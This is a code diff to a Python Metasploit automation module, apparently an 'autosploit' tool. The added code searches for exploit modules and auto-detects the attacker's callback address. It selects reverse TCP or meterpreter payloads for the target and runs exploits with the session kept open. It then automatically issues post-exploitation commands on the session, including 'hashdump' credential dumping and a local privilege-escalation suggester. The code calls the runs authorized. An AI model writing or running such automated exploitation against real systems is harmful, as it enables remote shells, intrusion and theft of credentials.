@@ -5,8 +5,10 @@ from __future__ import annotations
 import os
 import re
 import shutil
+import socket
 import subprocess
 import tempfile
+import csv
 from pathlib import Path
 from typing import Callable
 
@@ -26,6 +28,10 @@ SESSION_OPENED_RE = re.compile(
     r"\b(?:meterpreter|command shell|shell)\s+session\s+\d+\s+opened\b",
     re.IGNORECASE,
 )
+POST_EXPLOIT_METERPRETER_COMMANDS = ("sysinfo", "getuid", "ipconfig", "hashdump")
+POST_EXPLOIT_MODULE = "post/multi/recon/local_exploit_suggester"
+MSF_EXPLOIT_PATH_RE = re.compile(r"\bexploit/(?:[A-Za-z0-9_-]+/)*[A-Za-z0-9_-]+\b")
+MSF_PAYLOAD_PATH_RE = re.compile(r"\bpayload/(?:[A-Za-z0-9_-]+/)+[A-Za-z0-9_-]+\b")
 OptionPrompt = Callable[[CandidateModule, list[tuple[str, str]]], dict[str, str]]
 AUXILIARY_PROBE_OPTIONS: dict[str, dict[str, str]] = {
     "auxiliary/scanner/smb/smb_ms17_010": {
@@ -176,9 +182,9 @@ def _parse_option_table(raw_text: str) -> dict[str, tuple[str, bool, str]] | Non
             continue
         match = row_re.match(line)
         if not match:
-            # Stop at the next non-table section rather than guessing.
-            if options:
-                break
+            # Metasploit prints exploit, payload, and target option tables
+            # under separate headings; resume when the next table header appears.
+            in_table = False
             continue
         name, current, is_required, description = match.groups()
         options[name.upper()] = (
@@ -249,6 +255,87 @@ def _redact_option_values(raw_text: str, options: dict[str, str]) -> str:
     return redacted
 
 
+def detect_lhost(target: str) -> str:
+    """Select the local source address the OS would route toward a target."""
+    try:
+        addresses = socket.getaddrinfo(target, None, type=socket.SOCK_DGRAM)
+    except OSError:
+        return ""
+    for family, socktype, proto, _canonname, sockaddr in addresses:
+        probe = socket.socket(family, socktype, proto)
+        try:
+            port = 9
+            destination = (sockaddr[0], port, *sockaddr[2:]) if family == socket.AF_INET6 else (sockaddr[0], port)
+            probe.connect(destination)
+            local = str(probe.getsockname()[0])
+            if local and local not in ("0.0.0.0", "::"):
+                return local
+        except OSError:
+            continue
+        finally:
+            probe.close()
+    return ""
+
+
+def choose_compatible_payload(
+    payloads: list[str],
+    target: HostTarget | None = None,
+) -> str:
+    """Choose a reverse TCP payload that fits the target clues when possible."""
+    if not payloads:
+        return ""
+    identity = " ".join((target.os_name, target.architecture)).lower() if target else ""
+    if not identity.strip():
+        return ""
+    os_tokens = (
+        ("windows",) if "windows" in identity else
+        ("linux",) if "linux" in identity else
+        ("osx", "macos") if any(x in identity for x in ("mac os", "macos", "darwin", "os x")) else
+        ("bsd",) if "bsd" in identity else
+        ("solaris",) if any(x in identity for x in ("solaris", "sunos")) else
+        ("aix",) if "aix" in identity else
+        ()
+    )
+    arch = (target.architecture or "").lower() if target else ""
+    arch_tokens = (
+        ("x64", "x86_64", "amd64") if any(x in arch for x in ("x64", "x86_64", "amd64")) else
+        ("x86", "i386", "i686") if any(x in arch for x in ("x86", "i386", "i686")) else
+        ("aarch64", "arm64") if any(x in arch for x in ("aarch64", "arm64")) else
+        ()
+    )
+    if not os_tokens and not arch_tokens:
+        return ""
+    wants_x86 = bool(arch_tokens and arch_tokens[0] == "x86")
+
+    def architecture_matches(payload: str) -> bool:
+        lower = payload.lower()
+        if not arch_tokens:
+            return True
+        if any(f"/{token}/" in lower for token in arch_tokens):
+            return True
+        # Metasploit's unqualified Windows payload paths are the x86 variants;
+        # x64 payloads carry an explicit x64 path component.
+        return wants_x86 and "windows/" in lower and "/x64/" not in lower
+
+    candidates = [p for p in payloads if "reverse_tcp" in p]
+    if not candidates:
+        candidates = list(payloads)
+
+    def score(payload: str) -> tuple[int, int, int, str]:
+        lower = payload.lower()
+        os_score = int(any(token in lower for token in os_tokens)) if os_tokens else 0
+        arch_score = int(architecture_matches(lower)) if arch_tokens else 0
+        meterpreter_score = int("meterpreter" in lower)
+        return (-os_score, -arch_score, -meterpreter_score, lower)
+
+    selected = sorted(candidates, key=score)[0]
+    if os_tokens and not any(token in selected.lower() for token in os_tokens):
+        return ""
+    if arch_tokens and not architecture_matches(selected):
+        return ""
+    return selected
+
+
 class MetasploitRunner:
     """Runs non-destructive check probes and authorized exploit execution via msfconsole."""
 
@@ -315,7 +402,11 @@ class MetasploitRunner:
         cmd.extend([self.msf_path, "-q", "-r", rc_path])
         return cmd
 
-    def _execute_rc(self, lines: list[str]) -> tuple[str, int]:
+    def _execute_rc(
+        self,
+        lines: list[str],
+        timeout: int | None = None,
+    ) -> tuple[str, int]:
         rc_file = tempfile.NamedTemporaryFile(mode="w", suffix=".rc", delete=False, encoding="utf-8")
         try:
             rc_file.write("\n".join(lines) + "\n")
@@ -325,12 +416,13 @@ class MetasploitRunner:
             rc_file.close()
 
         try:
-            proc = self._runner(self._build_command(rc_path), self.timeout)
+            proc = self._runner(self._build_command(rc_path), timeout or self.timeout)
             combined = f"{proc.stdout or ''}\n{proc.stderr or ''}".strip()
             return combined, proc.returncode
         except subprocess.TimeoutExpired as exc:
             out = exc.stdout if isinstance(exc.stdout, str) else ""
-            return f"{out}\n[timeout after {self.timeout}s]".strip(), 124
+            limit = timeout or self.timeout
+            return f"{out}\n[timeout after {limit}s]".strip(), 124
         except OSError as exc:
             return f"[launch error: {exc}]", 1
         finally:
@@ -377,6 +469,63 @@ class MetasploitRunner:
         except OSError as exc:
             return False, f"OS error launching msfconsole: {exc}"
 
+    def search_exploit_modules(
+        self,
+        queries: list[str],
+    ) -> tuple[list[str], dict[str, str], str, int]:
+        """Run native Metasploit searches and return exploit paths plus check support."""
+        safe_queries = [
+            query.strip() for query in queries
+            if query and re.fullmatch(
+                r"(?:type:exploit|cve:[A-Za-z0-9_.-]+|name:[A-Za-z0-9_.+-]+|platform:[A-Za-z0-9_.+-]+)(?:\s+(?:type:exploit|cve:[A-Za-z0-9_.-]+|name:[A-Za-z0-9_.+-]+|platform:[A-Za-z0-9_.+-]+))*",
+                query.strip(),
+                re.IGNORECASE,
+            )
+        ]
+        if not safe_queries:
+            return [], {}, "", 0
+
+        check_support: dict[str, str] = {}
+        modules: list[str] = []
+        with tempfile.TemporaryDirectory(prefix="autosploit-msf-search-") as search_dir:
+            output_files: list[Path] = []
+            lines: list[str] = []
+            for index, query in enumerate(dict.fromkeys(safe_queries)):
+                output_file = Path(search_dir) / f"search_{index}.csv"
+                output_files.append(output_file)
+                lines.append(f"search -o {_quote_rc_value(output_file)} {query}")
+            lines.append("exit -y")
+            output, code = self._execute_rc(lines, timeout=max(self.timeout, 300))
+
+            for output_file in output_files:
+                try:
+                    with output_file.open(newline="", encoding="utf-8", errors="replace") as stream:
+                        rows = list(csv.reader(stream))
+                except OSError:
+                    continue
+                check_index: int | None = None
+                for row in rows:
+                    normalized = [cell.strip().lower() for cell in row]
+                    if "check" in normalized and any(cell in ("name", "fullname") for cell in normalized):
+                        check_index = normalized.index("check")
+                        continue
+                    found = next(
+                        (match.group(0) for cell in row
+                         if (match := MSF_EXPLOIT_PATH_RE.search(cell))),
+                        "",
+                    )
+                    if not found:
+                        continue
+                    modules.append(found)
+                    if check_index is not None and check_index < len(row):
+                        check_value = row[check_index].strip().lower()
+                        if check_value in {"yes", "no"}:
+                            check_support[found] = "supported" if check_value == "yes" else "unsupported"
+
+        if not modules:
+            modules.extend(MSF_EXPLOIT_PATH_RE.findall(output))
+        return list(dict.fromkeys(modules)), check_support, output, code
+
     def verify_candidate(
         self,
         candidate: CandidateModule,
@@ -404,33 +553,88 @@ class MetasploitRunner:
                 reason_prefix="Dry-run mode enabled; skipped live MSF check",
             )
 
+        if candidate.check_support == "unsupported":
+            fallback_verdict = self.fallback.analyze(
+                candidate,
+                target=target,
+                service=service,
+                nvd_by_cve=nvd_by_cve,
+                reason_prefix="Metasploit search reports that this module does not support check",
+            )
+            fallback_verdict.method = "msf_search_unsupported_fallback"
+            return fallback_verdict
+
         configured_options = {
             **self.msf_options,
             **self.msf_module_options.get(candidate.module, {}),
             **(candidate.module_options or {}),
         }
-        if self.lhost:
-            configured_options.setdefault("LHOST", self.lhost)
-            configured_options.setdefault("LPORT", str(self.lport))
+        effective_lhost = configured_options.get("LHOST") or self.lhost or detect_lhost(candidate.target_ip)
+        if effective_lhost:
+            configured_options.setdefault("LHOST", effective_lhost)
+        effective_lport = configured_options.get("LPORT") or str(self.lport)
+        configured_options.setdefault("LPORT", effective_lport)
         inspect_lines = [
             f"use {_quote_rc_value(candidate.module)}",
             f"set RHOSTS {_quote_rc_value(candidate.target_ip)}",
             f"set RPORT {_quote_rc_value(str(candidate.port))}",
             "show options",
+            "show payloads",
             "exit -y",
         ]
         option_output, option_code = self._execute_rc(inspect_lines)
         if option_code != 0:
-            summary = "MSF option inspection failed; verification was skipped"
+            if option_code == 124:
+                summary = (
+                    f"MSF option inspection timed out after {self.timeout}s; "
+                    "verification was skipped because required options could not be checked"
+                )
+                method = "msf_option_inspection_timeout"
+            else:
+                summary = "MSF option inspection failed; verification was skipped"
+                method = "msf_option_inspection_error"
             return VerificationVerdict(
                 candidate=candidate,
                 status=VerdictStatus.INCONCLUSIVE,
-                method="msf_option_validation",
+                method=method,
                 confidence="low",
                 summary=summary,
                 evidence=[summary],
                 raw_output=option_output,
             )
+
+        payloads = list(dict.fromkeys(MSF_PAYLOAD_PATH_RE.findall(option_output)))
+        requested_payload = configured_options.get("PAYLOAD", "")
+        selected_payload = requested_payload or choose_compatible_payload(payloads, target)
+        if selected_payload:
+            configured_options["PAYLOAD"] = selected_payload
+            payload_inspect_lines = [
+                f"use {_quote_rc_value(candidate.module)}",
+                f"set RHOSTS {_quote_rc_value(candidate.target_ip)}",
+                f"set RPORT {_quote_rc_value(str(candidate.port))}",
+                f"set PAYLOAD {_quote_rc_value(selected_payload)}",
+            ]
+            if configured_options.get("LHOST"):
+                payload_inspect_lines.append(
+                    f"set LHOST {_quote_rc_value(configured_options['LHOST'])}"
+                )
+            payload_inspect_lines.extend([
+                f"set LPORT {_quote_rc_value(effective_lport)}",
+                "show options",
+                "exit -y",
+            ])
+            option_output, option_code = self._execute_rc(payload_inspect_lines)
+            if option_code != 0:
+                summary = "MSF payload configuration failed; verification was skipped"
+                return VerificationVerdict(
+                    candidate=candidate,
+                    status=VerdictStatus.INCONCLUSIVE,
+                    method="msf_payload_configuration_error",
+                    confidence="low",
+                    summary=summary,
+                    evidence=[summary],
+                    raw_output=_redact_option_values(option_output, configured_options),
+                )
 
         option_schema = _parse_option_table(option_output)
         missing_options = _missing_required_options(option_output, configured_options)
@@ -457,8 +661,15 @@ class MetasploitRunner:
             })
             missing_options = _missing_required_options(option_output, configured_options)
         if missing_options:
-            missing_text = ", ".join(missing_options)
-            summary = f"MSF check skipped; required module options are not configured: {missing_text}"
+            option_details = option_schema or {}
+            missing_text = "; ".join(
+                f"{name}: {option_details.get(name, ('', True, 'No description supplied'))[2]}"
+                for name in missing_options
+            )
+            summary = (
+                "MSF check skipped; provide the missing required setting(s): "
+                f"{missing_text}"
+            )
             return VerificationVerdict(
                 candidate=candidate,
                 status=VerdictStatus.INCONCLUSIVE,
@@ -470,9 +681,21 @@ class MetasploitRunner:
             )
 
         supported_options = set(option_schema or {})
+        selected_payload = configured_options.get("PAYLOAD", "")
         configured_options = {
             name: value for name, value in configured_options.items()
             if name.upper() in supported_options
+        }
+        if selected_payload:
+            configured_options["PAYLOAD"] = selected_payload
+        applied_options: dict[str, str] = {}
+        for name in ("LHOST", "LPORT", "PAYLOAD"):
+            value = configured_options.get(name)
+            if value:
+                applied_options[name] = value
+        candidate.module_options = {
+            **(candidate.module_options or {}),
+            **applied_options,
         }
         self._resolved_module_options[
             (candidate.module, candidate.target_ip, candidate.port, candidate.protocol)
@@ -488,6 +711,28 @@ class MetasploitRunner:
         output, code = self._execute_rc(rc_lines)
         label, direct_verdict, summary = _classify_check_output(output, code)
         safe_output = _redact_option_values(output, configured_options)
+
+        if code == 124:
+            summary = f"MSF check timed out after {self.timeout}s; vulnerability status is inconclusive"
+            return VerificationVerdict(
+                candidate=candidate,
+                status=VerdictStatus.INCONCLUSIVE,
+                method="msf_check_timeout",
+                confidence="low",
+                summary=summary,
+                evidence=[summary],
+                raw_output=safe_output,
+            )
+        if label == "error":
+            return VerificationVerdict(
+                candidate=candidate,
+                status=VerdictStatus.INCONCLUSIVE,
+                method="msf_check_error",
+                confidence="low",
+                summary=f"MSF check failed: {summary}; vulnerability status is unknown",
+                evidence=[summary],
+                raw_output=safe_output,
+            )
 
         if direct_verdict == VerdictStatus.CONFIRMED_VULNERABLE:
             return VerificationVerdict(
@@ -512,13 +757,18 @@ class MetasploitRunner:
             )
 
         # Automatic fallback for unsupported, unknown, appears, detected, or option/error cases
-        return self.fallback.analyze(
+        fallback_verdict = self.fallback.analyze(
             candidate,
             target=target,
             service=service,
             nvd_by_cve=nvd_by_cve,
             reason_prefix=f"MSF check ({label}): {summary}",
         )
+        if label == "unsupported":
+            fallback_verdict.method = "msf_check_unsupported_fallback"
+        elif label in ("appears", "detected", "inconclusive"):
+            fallback_verdict.method = f"msf_check_{label}_fallback"
+        return fallback_verdict
 
     def run_auxiliary_probe(
         self,
@@ -547,6 +797,7 @@ class MetasploitRunner:
         self,
         verdict: VerificationVerdict,
         dry_run: bool = False,
+        target: HostTarget | None = None,
     ) -> dict[str, object]:
         """Execute a single explicitly authorized exploit module and inspect session output."""
         cand = verdict.candidate
@@ -573,14 +824,17 @@ class MetasploitRunner:
             **self._resolved_module_options.get(candidate_key, {}),
             **(cand.module_options or {}),
         }
-        if self.lhost:
-            configured_options.setdefault("LHOST", self.lhost)
-            configured_options.setdefault("LPORT", str(self.lport))
+        effective_lhost = configured_options.get("LHOST") or self.lhost or detect_lhost(cand.target_ip)
+        if effective_lhost:
+            configured_options.setdefault("LHOST", effective_lhost)
+        effective_lport = configured_options.get("LPORT") or str(self.lport)
+        configured_options.setdefault("LPORT", effective_lport)
         inspect_lines = [
             f"use {_quote_rc_value(cand.module)}",
             f"set RHOSTS {_quote_rc_value(cand.target_ip)}",
             f"set RPORT {_quote_rc_value(str(cand.port))}",
             "show options",
+            "show payloads",
             "exit -y",
         ]
         option_output, option_code = self._execute_rc(inspect_lines)
@@ -592,6 +846,36 @@ class MetasploitRunner:
                 "sessions": [],
                 "raw_output": option_output,
             }
+        payloads = list(dict.fromkeys(MSF_PAYLOAD_PATH_RE.findall(option_output)))
+        selected_payload = configured_options.get("PAYLOAD", "") or choose_compatible_payload(
+            payloads, target,
+        )
+        if selected_payload:
+            configured_options["PAYLOAD"] = selected_payload
+            payload_inspect_lines = [
+                f"use {_quote_rc_value(cand.module)}",
+                f"set RHOSTS {_quote_rc_value(cand.target_ip)}",
+                f"set RPORT {_quote_rc_value(str(cand.port))}",
+                f"set PAYLOAD {_quote_rc_value(selected_payload)}",
+            ]
+            if configured_options.get("LHOST"):
+                payload_inspect_lines.append(
+                    f"set LHOST {_quote_rc_value(configured_options['LHOST'])}"
+                )
+            payload_inspect_lines.extend([
+                f"set LPORT {_quote_rc_value(effective_lport)}",
+                "show options",
+                "exit -y",
+            ])
+            option_output, option_code = self._execute_rc(payload_inspect_lines)
+            if option_code != 0:
+                return {
+                    "module": cand.module,
+                    "target": f"{cand.target_ip}:{cand.port}/{cand.protocol}",
+                    "status": "payload_configuration_failed",
+                    "sessions": [],
+                    "raw_output": _redact_option_values(option_output, configured_options),
+                }
         option_schema = _parse_option_table(option_output)
         if option_schema is None:
             return {
@@ -612,10 +896,13 @@ class MetasploitRunner:
                 "raw_output": option_output,
             }
         supported_options = set(option_schema)
+        selected_payload = configured_options.get("PAYLOAD", "")
         configured_options = {
             name: value for name, value in configured_options.items()
             if name.upper() in supported_options
         }
+        if selected_payload:
+            configured_options["PAYLOAD"] = selected_payload
         rc_lines = [
             f"use {_quote_rc_value(cand.module)}",
             f"set RHOSTS {_quote_rc_value(cand.target_ip)}",
@@ -623,9 +910,17 @@ class MetasploitRunner:
         ]
         for opt_k, opt_v in configured_options.items():
             rc_lines.append(f"set {_quote_rc_value(str(opt_k).upper())} {_quote_rc_value(str(opt_v))}")
-        rc_lines.extend(["exploit -j", "exit -y"])
+        # Keep the same msfconsole process alive after the authorized exploit so
+        # the newly created session remains available for the requested post phase.
+        rc_lines.extend(["exploit -z", "sleep 2"])
+        rc_lines.extend(
+            f"sessions -C {_quote_rc_value(command)}"
+            for command in POST_EXPLOIT_METERPRETER_COMMANDS
+        )
+        rc_lines.append(f"sessions -s {_quote_rc_value(POST_EXPLOIT_MODULE)}")
+        rc_lines.append("exit -y")
 
-        output, code = self._execute_rc(rc_lines)
+        output, code = self._execute_rc(rc_lines, timeout=max(self.timeout, 600))
         safe_output = _redact_option_values(output, configured_options)
         sessions = [line.strip() for line in output.splitlines() if SESSION_OPENED_RE.search(line)]
         status = "session_opened" if sessions else ("completed_no_session" if code == 0 else f"exit_{code}")
@@ -634,5 +929,10 @@ class MetasploitRunner:
             "target": f"{cand.target_ip}:{cand.port}/{cand.protocol}",
             "status": status,
             "sessions": sessions,
+            "post_exploitation": {
+                "status": "attempted" if sessions else "skipped_no_session",
+                "meterpreter_commands": list(POST_EXPLOIT_METERPRETER_COMMANDS),
+                "post_module": POST_EXPLOIT_MODULE,
+            },
             "raw_output": safe_output,
         }
